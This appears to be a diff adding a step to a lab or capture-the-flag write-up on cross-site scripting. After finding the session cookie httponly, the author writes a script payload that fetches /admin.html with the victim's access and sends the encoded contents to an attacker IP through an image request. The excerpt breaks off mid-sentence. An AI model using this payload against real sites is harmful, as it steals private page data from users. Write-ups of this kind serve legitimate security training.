@@ -236,7 +236,18 @@ But the session is not being exfiltrated
 
 The sessions have the `httponly` flag set, this is causing the issue
 
+So i cant read the cookie but i can use his access to exfil the page contents
 
+```javascript
+<script>
+var x=new XMLHttpRequest();
+x.open("GET","/admin.html",false);
+x.send();
+new Image().src="http://10.200.146.247/?d="+btoa(unescape(encodeURIComponent(x.responseText)));
+</script>
+```
+
+Since i know `/admin.html` exists ill use this payload to use force the 
 
 
 
